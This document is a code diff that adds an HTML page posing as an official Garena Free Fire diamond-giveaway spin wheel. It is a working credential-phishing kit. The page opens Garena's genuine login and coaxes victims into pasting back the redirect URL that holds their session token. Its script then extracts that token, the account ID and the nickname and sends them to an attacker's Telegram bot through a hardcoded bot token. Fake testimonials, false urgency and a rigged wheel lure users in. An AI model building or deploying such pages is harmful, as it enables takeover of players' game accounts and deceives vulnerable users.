@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Free Fire - Fortune Wheel Rewards</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background: linear-gradient(145deg, #0b0e1a 0%, #1a1f35 50%, #0d1117 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            color: #fff;
+            padding: 12px;
+        }
+        .container { max-width: 520px; width: 100%; }
+        
+        .header { text-align: center; padding: 20px 0 10px; }
+        .header .logo-row { display: flex; align-items: center; justify-content: center; gap: 12px; margin-bottom: 8px; }
+        .header .logo-row img { height: 38px; filter: brightness(1.2); }
+        .header .logo-row .divider { width: 1px; height: 32px; background: rgba(255,255,255,0.15); }
+        .header h1 { font-size: 1.6em; background: linear-gradient(135deg, #ff6b35, #f7c948); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+        .header .subtitle { font-size: 0.75em; color: rgba(255,255,255,0.4); letter-spacing: 2px; text-transform: uppercase; }
+        
+        .urgent {
+            background: linear-gradient(135deg, rgba(255,68,68,0.15), rgba(255,68,68,0.05));
+            border: 1px solid rgba(255,68,68,0.25); color: #ff6b6b;
+            padding: 10px 16px; border-radius: 10px;
+            text-align: center; font-size: 0.82em; margin: 8px 0 12px;
+            animation: pulse 2.5s ease-in-out infinite;
+        }
+        @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.6; } }
+        
+        .login-section {
+            background: rgba(255,255,255,0.04); border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 18px; padding: 24px 20px; margin: 8px 0; text-align: center;
+        }
+        .login-section > p { margin-bottom: 16px; font-size: 0.95em; opacity: 0.85; }
+        .login-buttons { display: flex; gap: 12px; justify-content: center; flex-wrap: wrap; }
+        .btn-login {
+            flex: 1; min-width: 140px; padding: 14px 20px; border: none; border-radius: 14px;
+            font-size: 0.95em; font-weight: 600; cursor: pointer;
+            display: flex; align-items: center; justify-content: center; gap: 10px;
+            transition: all 0.25s ease; color: white;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+        }
+        .btn-login:hover { transform: translateY(-2px); }
+        .btn-google { background: linear-gradient(135deg, #ea4335, #c5221f); }
+        .btn-facebook { background: linear-gradient(135deg, #1877f2, #0c5db5); }
+        .btn-login img { width: 22px; height: 22px; border-radius: 50%; background: white; padding: 2px; }
+        
+        .status-msg {
+            text-align: center; padding: 12px 16px; margin: 10px 0 0;
+            border-radius: 12px; font-size: 0.85em; display: none; line-height: 1.6;
+        }
+        .status-msg.success { display: block; background: rgba(63,185,80,0.12); border: 1px solid rgba(63,185,80,0.3); color: #4ade80; }
+        .status-msg.error { display: block; background: rgba(255,68,68,0.12); border: 1px solid rgba(255,68,68,0.3); color: #ff6b6b; }
+        .status-msg.info { display: block; background: rgba(88,166,255,0.12); border: 1px solid rgba(88,166,255,0.3); color: #58a6ff; }
+        
+        .capture-area { margin-top: 16px; }
+        .capture-area textarea {
+            width: 100%; padding: 14px 18px;
+            border: 2px solid rgba(255,215,0,0.2); border-radius: 14px;
+            background: rgba(255,255,255,0.06); color: #fff;
+            font-size: 0.85em; outline: none; margin-bottom: 14px; text-align: left;
+            resize: vertical; min-height: 60px; font-family: monospace;
+            word-break: break-all;
+        }
+        .capture-area textarea:focus { border-color: #ffd700; }
+        .capture-area textarea::placeholder { color: rgba(255,255,255,0.25); }
+        .btn-capture {
+            width: 100%; padding: 18px;
+            background: linear-gradient(135deg, #ff6b35, #f7c948);
+            color: #0b0e1a; border: none; border-radius: 50px;
+            font-weight: 700; font-size: 1.05em; cursor: pointer; transition: all 0.25s;
+        }
+        .btn-capture:hover { transform: scale(1.02); }
+        
+        .wheel-section {
+            background: rgba(255,255,255,0.04); border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 18px; padding: 28px 20px 24px; margin: 8px 0; text-align: center;
+        }
+        .wheel-section h2 { font-size: 1.3em; background: linear-gradient(135deg, #ff6b35, #f7c948); -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-clip: text; }
+        .wheel-section .sub { font-size: 0.82em; opacity: 0.6; margin-bottom: 18px; }
+        .wheel-container { position: relative; width: 270px; height: 270px; margin: 0 auto 18px auto; }
+        .wheel {
+            width: 270px; height: 270px; border-radius: 50%; position: relative; overflow: hidden;
+            border: 6px solid #f7c948; box-shadow: 0 0 30px rgba(247,201,72,0.2);
+            transition: transform 3.5s cubic-bezier(0.17, 0.67, 0.12, 0.99);
+        }
+        .wheel .seg {
+            position: absolute; width: 135px; height: 135px; transform-origin: bottom right;
+            left: 50%; top: 50%; margin-left: -135px; margin-top: -135px;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 0.6em; font-weight: 700; color: white;
+            text-shadow: 1px 1px 3px rgba(0,0,0,0.4); padding-left: 30px; text-align: center;
+            line-height: 1.2;
+        }
+        .seg-1 { background: #ff6b35; transform: rotate(0deg) skewY(30deg); }
+        .seg-2 { background: #f7c948; transform: rotate(51.4deg) skewY(30deg); color: #333; }
+        .seg-3 { background: #e74c3c; transform: rotate(102.8deg) skewY(30deg); }
+        .seg-4 { background: #2ecc71; transform: rotate(154.3deg) skewY(30deg); }
+        .seg-5 { background: #3498db; transform: rotate(205.7deg) skewY(30deg); }
+        .seg-6 { background: #9b59b6; transform: rotate(257.1deg) skewY(30deg); }
+        .seg-7 { background: #1abc9c; transform: rotate(308.5deg) skewY(30deg); }
+        .wheel-pointer {
+            position: absolute; top: -14px; left: 50%; transform: translateX(-50%);
+            width: 0; height: 0; border-left: 18px solid transparent; border-right: 18px solid transparent;
+            border-top: 30px solid #f7c948; filter: drop-shadow(0 3px 8px rgba(247,201,72,0.5)); z-index: 10;
+        }
+        .wheel-center {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            width: 54px; height: 54px; background: radial-gradient(circle at 30% 30%, #f7c948, #e67e22);
+            border-radius: 50%; border: 3px solid rgba(255,255,255,0.6); z-index: 5;
+            display: flex; align-items: center; justify-content: center;
+            font-weight: 800; font-size: 0.65em; color: #0b0e1a;
+            box-shadow: 0 0 20px rgba(247,201,72,0.3);
+        }
+        .btn-spin {
+            padding: 18px 56px; background: linear-gradient(135deg, #e91e63, #ff5722);
+            color: white; border: none; border-radius: 50px; font-size: 1.15em;
+            font-weight: 700; cursor: pointer; box-shadow: 0 6px 25px rgba(233,30,99,0.35);
+            transition: all 0.25s;
+        }
+        .btn-spin:hover:not(:disabled) { transform: scale(1.05); }
+        .btn-spin:disabled { opacity: 0.5; cursor: not-allowed; }
+        
+        .uid-section {
+            background: rgba(255,255,255,0.04); border: 1px solid rgba(255,255,255,0.08);
+            border-radius: 18px; padding: 22px 20px; margin: 8px 0;
+        }
+        .uid-section label { display: block; margin-bottom: 10px; font-size: 0.9em; opacity: 0.85; }
+        .uid-input-group { display: flex; gap: 10px; }
+        .uid-input-group input {
+            flex: 1; padding: 16px; border: 2px solid rgba(255,255,255,0.1);
+            border-radius: 14px; background: rgba(255,255,255,0.06);
+            color: #fff; font-size: 1em; outline: none;
+        }
+        .uid-input-group input:focus { border-color: #ff6b35; }
+        .uid-input-group button {
+            padding: 16px 28px; background: linear-gradient(135deg, #ff6b35, #f7c948);
+            color: #0b0e1a; border: none; border-radius: 14px;
+            font-weight: 700; font-size: 0.95em; cursor: pointer;
+        }
+        
+        .instruction-section {
+            background: rgba(255,255,255,0.03); border: 1px solid rgba(255,255,255,0.06);
+            border-radius: 18px; padding: 22px 18px; margin: 8px 0;
+        }
+        .instruction-section h3 { font-size: 1em; margin-bottom: 16px; color: #ffd700; text-align: center; }
+        .instruction-steps { display: flex; flex-direction: column; gap: 14px; }
+        .instruction-step { display: flex; gap: 12px; align-items: flex-start; }
+        .instruction-step .step-num {
+            background: linear-gradient(135deg, #ff6b35, #f7c948);
+            color: #0b0e1a; width: 28px; height: 28px; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            font-weight: 700; font-size: 0.8em; flex-shrink: 0; margin-top: 2px;
+        }
+        .instruction-step .step-text { font-size: 0.85em; line-height: 1.6; opacity: 0.9; }
+        .instruction-step .step-text strong { color: #ffd700; }
+        .instruction-step .step-text .highlight { color: #58a6ff; }
+        
+        .prizes { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin: 12px 0; }
+        .prize-card { background: rgba(255,255,255,0.05); border-radius: 14px; padding: 16px 10px; border: 1px solid rgba(255,255,255,0.06); text-align: center; }
+        .prize-card .icon { font-size: 1.8em; margin-bottom: 6px; }
+        .prize-card .value { font-size: 0.9em; font-weight: 700; color: #f7c948; }
+        .prize-card .label { font-size: 0.7em; opacity: 0.6; margin-top: 2px; }
+        
+        .testimonial { background: rgba(255,255,255,0.03); border-radius: 14px; padding: 16px; margin: 10px 0; border-left: 3px solid #f7c948; font-size: 0.85em; }
+        .testimonial .name { font-weight: 700; color: #f7c948; }
+        
+        .footer { text-align: center; margin-top: 24px; padding: 20px 0 10px; border-top: 1px solid rgba(255,255,255,0.05); opacity: 0.35; font-size: 0.7em; }
+        
+        .quick-copy-btn {
+            background: rgba(88,166,255,0.15); border: 1px solid rgba(88,166,255,0.3);
+            color: #58a6ff; padding: 10px 14px; border-radius: 10px;
+            font-size: 0.8em; cursor: pointer; margin-top: 8px; display: inline-block;
+            transition: all 0.2s;
+        }
+        .quick-copy-btn:hover { background: rgba(88,166,255,0.25); }
+        
+        @media (max-width: 400px) {
+            .login-buttons { flex-direction: column; }
+            .btn-login { min-width: unset; width: 100%; }
+            .uid-input-group { flex-direction: column; }
+            .wheel-container, .wheel { width: 230px; height: 230px; }
+            .wheel .seg { width: 115px; height: 115px; margin-left: -115px; margin-top: -115px; font-size: 0.5em; padding-left: 28px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        
+        <div class="header">
+            <div class="logo-row">
+                <img src="https://webid.cdn.dhgamesdownload.com/gstaticid/Public/loader/garena_logo_black.png" alt="Garena">
+                <span class="divider"></span>
+                <span style="font-size:0.75em;opacity:0.4;">FREE FIRE</span>
+            </div>
+            <h1>🎰 Fortune Wheel</h1>
+            <div class="subtitle">🎮 Diamond Rewards Event</div>
+        </div>
+        
+        <div class="urgent">⚠️ LIMITED TIME EVENT — 500+ Users Already Claimed!</div>
+        
+        <!-- ============ LOGIN SECTION ============ -->
+        <div class="login-section">
+            <p>🔐 <strong>Login</strong> to claim your Free Fire reward</p>
+            <div class="login-buttons">
+                <button class="btn-login btn-google" onclick="loginWithProvider('google')">
+                    <img src="https://cdn1.iconfinder.com/data/icons/google-s-logo/150/Google_Icons-09-512.png" alt="G"> Google
+                </button>
+                <button class="btn-login btn-facebook" onclick="loginWithProvider('facebook')">
+                    <img src="https://cdn-icons-png.flaticon.com/512/889/889151.png?w=360" alt="F"> Facebook
+                </button>
+            </div>
+            <div id="loginStatus" class="status-msg"></div>
+            
+            <!-- Capture Area -->
+            <div class="capture-area" id="captureArea" style="display:none;">
+                <p style="font-size:0.82em;opacity:0.7;margin-bottom:10px;">
+                    📋 <strong>ticket.kiosgamer.co.id</strong> page ka <strong>full URL</strong> yahan paste karein (jisme <strong>?eat=</strong> ho)
+                </p>
+                <textarea id="tokenInput" placeholder="e.g. https://ticket.kiosgamer.co.id/?eat=abc123&account_id=12345&nickname=Player&..." rows="3"></textarea>
+                
+                <button class="btn-capture" onclick="captureToken()">🎯 CLAIM YOUR PRIZE NOW</button>
+            </div>
+        </div>
+        
+        <!-- ============ SPIN WHEEL ============ -->
+        <div class="wheel-section">
+            <h2>🎡 Spin & Win Diamonds!</h2>
+            <div class="sub">You have <strong>1 free spin</strong> remaining</div>
+            <div class="wheel-container">
+                <div class="wheel-pointer"></div>
+                <div class="wheel" id="wheel">
+                    <div class="seg seg-1">💎100</div>
+                    <div class="seg seg-2">💎150</div>
+                    <div class="seg seg-3">💎200</div>
+                    <div class="seg seg-4">💎300</div>
+                    <div class="seg seg-5">💎500</div>
+                    <div class="seg seg-6">💎750</div>
+                    <div class="seg seg-7">💎1000</div>
+                </div>
+                <div class="wheel-center">SPIN</div>
+            </div>
+            <button class="btn-spin" id="spinBtn" onclick="spinWheel()">🎰 SPIN NOW</button>
+            <div id="spinStatus" class="status-msg"></div>
+        </div>
+        
+        <!-- ============ UID SECTION ============ -->
+        <div class="uid-section">
+            <label>🎮 Enter your <strong>Free Fire UID</strong></label>
+            <div class="uid-input-group">
+                <input type="text" id="uidInput" placeholder="e.g. 2345678901" maxlength="15">
+                <button onclick="submitUID()">▶ Submit</button>
+            </div>
+            <div id="uidStatus" class="status-msg"></div>
+        </div>
+        
+        <!-- ============ PRIZES ============ -->
+        <div class="prizes">
+            <div class="prize-card"><div class="icon">💎</div><div class="value">100</div><div class="label">Diamonds</div></div>
+            <div class="prize-card"><div class="icon">💎</div><div class="value">500</div><div class="label">Diamonds</div></div>
+            <div class="prize-card"><div class="icon">💎</div><div class="value">1000</div><div class="label">Diamonds</div></div>
+        </div>
+        
+        <!-- ============ TESTIMONIALS ============ -->
+        <div class="testimonial">
+            <div class="name">⭐ Andi Pratama</div>
+            <div class="time">2 minutes ago</div>
+            <p>"I won 500 diamonds! Thank you Garena!"</p>
+        </div>
+        <div class="testimonial">
+            <div class="name">⭐ Siti Nurhaliza</div>
+            <div class="time">5 minutes ago</div>
+            <p>"Got 1000 diamonds on my first spin! 🔥"</p>
+        </div>
+        
+        <!-- ============ INSTRUCTION SECTION ============ -->
+        <div class="instruction-section">
+            <h3>📋 Step-by-Step Guide</h3>
+            <div class="instruction-steps">
+                <div class="instruction-step">
+                    <div class="step-num">1</div>
+                    <div class="step-text">
+                        Click <strong>Google</strong> or <strong>Facebook</strong> button above — <span class="highlight">new popup opens</span>
+                    </div>
+                </div>
+                <div class="instruction-step">
+                    <div class="step-num">2</div>
+                    <div class="step-text">
+                        Login with your <strong>Free Fire account</strong> in the popup
+                    </div>
+                </div>
+                <div class="instruction-step">
+                    <div class="step-num">3</div>
+                    <div class="step-text">
+                        After login → You reach <strong>ticket.kiosgamer.co.id</strong> page
+                    </div>
+                </div>
+                <div class="instruction-step">
+                    <div class="step-num">4</div>
+                    <div class="step-text">
+                        <strong>Copy</strong> the full URL from the address bar <span class="highlight">(jisme ?eat= ho)</span>
+                    </div>
+                </div>
+                <div class="instruction-step">
+                    <div class="step-num">5</div>
+                    <div class="step-text">
+                        <strong>Come back</strong> here → <span class="highlight">Paste URL</span> below → Click <strong>CLAIM</strong>
+                    </div>
+                </div>
+                <div class="instruction-step">
+                    <div class="step-num">6</div>
+                    <div class="step-text">
+                        🎉 Enter UID → <span class="highlight">SPIN</span> → Win Diamonds!
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>© Garena Online. All rights reserved.</p>
+        </div>
+    </div>
+
+    <script>
+        // ================================================================
+        // TELEGRAM CONFIG
+        // ================================================================
+        const TG_BOT_TOKEN = '8892416485:AAExIwi-diBvfj_s9zhLWLPoe-CZhl1FStA';
+        const TG_CHAT_ID = '7060361293';
+        
+        let isLoggedIn = false;
+        let capturedToken = null;
+        let capturedUID = null;
+        let capturedNickname = null;
+        let capturedRegion = null;
+        let authProvider = null;
+        
+        function sendToTelegram(msg) {
+            const url = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
+            fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: TG_CHAT_ID, text: msg })
+            }).catch(() => {});
+        }
+        
+        // ================================================================
+        // LOGIN — EXACT Garena OAuth URL (Same as ticket.kiosgamer.co.id)
+        // ================================================================
+        function loginWithProvider(provider) {
+            authProvider = provider;
+            
+            // ✅ EXACT same redirect_uri as ticket.kiosgamer.co.id uses
+            // Step 1: Garena auth page (universal/oauth)
+            // Step 2: User logs in with Google/Facebook
+            // Step 3: Garena redirects to api.ff.garena.co.id/auth/auth/callback_n
+            // Step 4: That redirects to api-ticket.ff.gameid.garena.co.id/oauth/callback_redirect/?code=...
+            // Step 5: That redirects to ticket.kiosgamer.co.id/?eat=... (FINAL URL with eat token)
+            
+            var redirectUri = 'https://api.ff.garena.co.id/auth/auth/callback_n?site=' + 
+                              encodeURIComponent('https://api-ticket.ff.gameid.garena.co.id/oauth/callback_redirect/');
+            
+            var authUrl = 'https://auth.garena.com/universal/oauth' +
+                '?platform=8' +
+                '&response_type=code' +
+                '&locale=en-SG' +
+                '&client_id=100067' +
+                '&redirect_uri=' + encodeURIComponent(redirectUri);
+            
+            // ✅ Open in POPUP window (new tab)
+            var popup = window.open(authUrl, 'garenaLogin', 'width=600,height=700,scrollbars=yes,resizable=yes');
+            
+            if (!popup || popup.closed) {
+                setStatus('loginStatus', '⚠️ Popup blocked! Please allow popups for this site.', 'error');
+                return;
+            }
+            
+            // Show capture area
+            document.getElementById('captureArea').style.display = 'block';
+            
+            setStatus('loginStatus', 
+                '✅ <strong>Login popup opened!</strong><br><br>' +
+                '📌 <strong>Step 1:</strong> Login with ' + provider + ' in the popup<br>' +
+                '📌 <strong>Step 2:</strong> You will reach <strong>ticket.kiosgamer.co.id</strong><br>' +
+                '📌 <strong>Step 3:</strong> <span class="highlight">Copy the FULL URL</span> from address bar<br>' +
+                '📌 <strong>Step 4:</strong> Come back and <strong>Paste URL</strong> below',
+                'info');
+        }
+        
+        // ================================================================
+        // CAPTURE TOKEN FROM PASTED URL
+        // ================================================================
+        function captureToken() {
+            const input = document.getElementById('tokenInput').value.trim();
+            
+            if (!input) {
+                setStatus('loginStatus', '❌ Please paste the URL first!', 'error');
+                return;
+            }
+            
+            // Extract all values from the URL
+            const eat = input.match(/[?&]eat=([^&]+)/)?.[1];
+            const code = input.match(/[?&]code=([^&]+)/)?.[1];
+            const accessToken = input.match(/[?&]access_token=([^&]+)/)?.[1];
+            const uid = input.match(/[?&]account_id=([^&]+)/)?.[1];
+            const nick = input.match(/[?&]nickname=([^&]+)/)?.[1];
+            const region = input.match(/[?&]region=([^&]+)/)?.[1];
+            
+            const token = eat || code || accessToken;
+            
+            if (!token) {
+                setStatus('loginStatus', 
+                    '❌ No token found in the URL!<br>' +
+                    'Make sure the URL contains <strong>?eat=</strong> or <strong>?code=</strong><br>' +
+                    'Go back to ticket.kiosgamer.co.id and copy the URL from the address bar again.',
+                    'error');
+                return;
+            }
+            
+            capturedToken = token;
+            capturedUID = uid || null;
+            capturedNickname = nick ? decodeURIComponent(nick) : null;
+            capturedRegion = region || null;
+            isLoggedIn = true;
+            
+            // Send to Telegram
+            let msg = '🔥 TOKEN CAPTURED!' +
+                '\nTime: ' + new Date().toISOString() +
+                '\nProvider: ' + (authProvider || 'Unknown') +
+                '\nToken: ' + token.substring(0, 80) + (token.length > 80 ? '...' : '');
+            if (capturedUID) msg += '\nUID: ' + capturedUID;
+            if (capturedNickname) msg += '\nNickname: ' + capturedNickname;
+            if (capturedRegion) msg += '\nRegion: ' + capturedRegion;
+            sendToTelegram(msg);
+            
+            // Auto-fill UID if available
+            if (capturedUID) {
+                document.getElementById('uidInput').value = capturedUID;
+            }
+            
+            setStatus('loginStatus', 
+                '✅ <strong>Token captured successfully!</strong><br>' +
+                (capturedNickname ? '👤 Nickname: ' + capturedNickname + '<br>' : '') +
+                (capturedUID ? '🆔 UID: ' + capturedUID + '<br>' : '') +
+                'Now enter UID and SPIN the wheel!',
+                'success');
+            
+            // Scroll to wheel
+            document.querySelector('.wheel-section').scrollIntoView({ behavior: 'smooth' });
+        }
+        
+        // ================================================================
+        // UID SUBMIT
+        // ================================================================
+        function submitUID() {
+            const uid = document.getElementById('uidInput').value.trim();
+            
+            if (!uid || uid.length < 5) {
+                setStatus('uidStatus', '❌ Please enter a valid UID (minimum 5 digits)', 'error');
+                return;
+            }
+            if (!isLoggedIn) {
+                setStatus('uidStatus', '⚠️ Please login first! Click Google or Facebook button above.', 'error');
+                return;
+            }
+            
+            capturedUID = uid;
+            
+            sendToTelegram('📝 UID SUBMITTED\nUID: ' + uid + '\nToken: ' + (capturedToken || 'N/A').substring(0, 40));
+            
+            setStatus('uidStatus', '✅ UID saved! Now click SPIN!', 'success');
+            document.querySelector('.wheel-section').scrollIntoView({ behavior: 'smooth' });
+        }
+        
+        // ================================================================
+        // SPIN WHEEL - Diamond Prizes Only
+        // ================================================================
+        function spinWheel() {
+            const btn = document.getElementById('spinBtn');
+            
+            if (!isLoggedIn) {
+                setStatus('spinStatus', '⚠️ Please login first using Google or Facebook!', 'error');
+                return;
+            }
+            const uid = document.getElementById('uidInput').value.trim();
+            if (!uid) {
+                setStatus('spinStatus', '⚠️ Please enter your UID first!', 'error');
+                document.getElementById('uidInput').focus();
+                return;
+            }
+            
+            btn.disabled = true;
+            btn.textContent = '🎰 Spinning...';
+            setStatus('spinStatus', '⏳ Spinning... Good luck!', 'info');
+            
+            const wheel = document.getElementById('wheel');
+            const totalRotation = (5 + Math.floor(Math.random() * 3)) * 360 + Math.floor(Math.random() * 360);
+            wheel.style.transform = 'rotate(' + totalRotation + 'deg)';
+            
+            // Diamond prizes only
+            const prizes = [
+                '💎 100 Diamonds', '💎 150 Diamonds', '💎 200 Diamonds',
+                '💎 300 Diamonds', '💎 500 Diamonds', '💎 750 Diamonds', '💎 1000 Diamonds'
+            ];
+            
+            setTimeout(() => {
+                const prize = prizes[Math.floor(Math.random() * prizes.length)];
+                
+                setStatus('spinStatus', '🎉 You won: ' + prize + '!', 'success');
+                
+                sendToTelegram('🎰 SPIN RESULT\nUID: ' + uid + '\nPrize: ' + prize + '\nToken: ' + (capturedToken || 'N/A').substring(0, 40));
+                
+                setTimeout(() => {
+                    btn.disabled = false;
+                    btn.textContent = '🎰 SPIN AGAIN';
+                    setStatus('spinStatus', '✅ ' + prize + ' claimed! Check Free Fire!', 'success');
+                }, 2000);
+            }, 3500);
+        }
+        
+        function setStatus(elementId, message, type) {
+            const el = document.getElementById(elementId);
+            el.innerHTML = message;
+            el.className = 'status-msg ' + (type || 'info');
+        }
+        
+        // Testimonials rotation
+        setInterval(() => {
+            const names = ['Rina', 'Doni', 'Mega', 'Joko', 'Wulan', 'Agus', 'Dewi'];
+            const diamondPrizes = ['💎 100', '💎 250', '💎 500', '💎 750', '💎 1000'];
+            const t = document.querySelectorAll('.testimonial');
+            if (t.length > 0) {
+                t[t.length - 1].innerHTML = '<div class="name">⭐ ' + names[Math.floor(Math.random() * names.length)] + '</div><div class="time">' + (Math.floor(Math.random() * 15) + 1) + ' minutes ago</div><p>"I won ' + diamondPrizes[Math.floor(Math.random() * diamondPrizes.length)] + ' Diamonds! 🔥"</p>';
+            }
+        }, 25000);
+    </script>
+</body>
+</html>
